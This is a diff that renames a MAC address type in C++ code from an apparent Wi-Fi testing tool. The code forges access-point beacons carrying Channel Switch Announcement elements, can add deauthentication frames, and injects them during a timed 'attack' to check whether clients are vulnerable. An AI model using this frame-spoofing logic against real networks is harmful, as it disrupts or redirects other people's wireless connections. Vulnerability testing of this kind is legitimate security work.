@@ -70,7 +70,7 @@ static void patch_ies(frame_raw_t &raw, const Channel &ap_channel) {
 		raw.insert(raw.end(), ie.data.begin(), ie.data.end());
 	}
 }
-frame_raw_t get_CSA_beacon(const HWAddress<6> &ap_mac, const Channel &ap_channel, const Channel &new_channel,
+frame_raw_t get_CSA_beacon(const MacAddr &ap_mac, const Channel &ap_channel, const Channel &new_channel,
 	const int switch_count, const frame_raw_t *src_raw) {
 	static const auto make_minimal = [] {
 		frame_raw_t b(sizeof(dot11::MgmtHdr) + dot11::BEACON_FIXED, 0);
@@ -80,8 +80,8 @@ frame_raw_t get_CSA_beacon(const HWAddress<6> &ap_mac, const Channel &ap_channel
 	frame_raw_t raw = ensure_radiotap(src_raw ? *src_raw : make_minimal());
 	const size_t hdr = radiotap::get_rt_len(raw);
 	fill_n(raw.begin() + static_cast<ptrdiff_t>(hdr + offsetof(dot11::MgmtHdr, addr1)), dot11::MAC_ADDRESS_SIZE, uint8_t{0xFF});
-	ranges::copy(ap_mac, raw.begin() + static_cast<ptrdiff_t>(hdr + offsetof(dot11::MgmtHdr, addr2)));
-	ranges::copy(ap_mac, raw.begin() + static_cast<ptrdiff_t>(hdr + offsetof(dot11::MgmtHdr, addr3)));
+	ranges::copy(ap_mac.bytes, raw.begin() + static_cast<ptrdiff_t>(hdr + offsetof(dot11::MgmtHdr, addr2)));
+	ranges::copy(ap_mac.bytes, raw.begin() + static_cast<ptrdiff_t>(hdr + offsetof(dot11::MgmtHdr, addr3)));
 	// CSA IE: mode=1, new_channel, switch_count
 	dot11::push_ie(raw, dot11::IE_CSA,  array<uint8_t, 3>{1, new_channel.ch_num, static_cast<uint8_t>(switch_count)});
 	// ECSA IE: mode=1, operating_class, new_channel, switch_count (required for 5 GHz)
@@ -89,8 +89,8 @@ frame_raw_t get_CSA_beacon(const HWAddress<6> &ap_mac, const Channel &ap_channel
 	patch_ies(raw, ap_channel);
 	return raw;
 }
-vector<frame_raw_t> get_CSA_frames(const HWAddress<6> &ap_mac, const Channel &ap_channel,
-	const Channel &new_channel, const unique_ptr<Dot11Beacon> &beacon, const HWAddress<6> &sta_mac,
+vector<frame_raw_t> get_CSA_frames(const MacAddr &ap_mac, const Channel &ap_channel,
+	const Channel &new_channel, const unique_ptr<Dot11Beacon> &beacon, const MacAddr &sta_mac,
 	const bool add_deauth) {
 	vector<frame_raw_t> frames;
 	const frame_raw_t src_raw = beacon ? beacon->serialize() : frame_raw_t{};
@@ -124,14 +124,14 @@ static void send_CSA_frames(PacketSender &sender, vector<frame_raw_t> &frames, c
 		sender.send(rt);
 	}
 }
-void check_vulnerable(const HWAddress<6> &ap_mac, const HWAddress<6> &sta_mac, const string &iface_name,
+void check_vulnerable(const MacAddr &ap_mac, const MacAddr &sta_mac, const string &iface_name,
 	const string &ssid, const Channel &ap_channel, const Channel &new_channel, const int ms_interval,
 	const int attack_time, const int RSN_scan_timeout_sec , const optional<string> &netns) {
 	netlink_helper::NetNSContext ns_ctx(netns);
 	PacketSender sender{ iface_name };
 	const auto end_time = steady_clock::now() + seconds(attack_time);
 	const unique_ptr<Dot11Beacon> beacon =
-		scan::RSN_scan(iface_name, RSN_scan_timeout_sec, ap_mac, nullopt, netns);
+		scan::RSN_scan(iface_name, RSN_scan_timeout_sec, tins_mac(ap_mac), nullopt, netns);
 	if(!beacon) throw run_err("Not found beacon for reproduce");
 	const uint64_t ap_tsf0 = beacon->timestamp();
 	const auto scan_time = steady_clock::now();
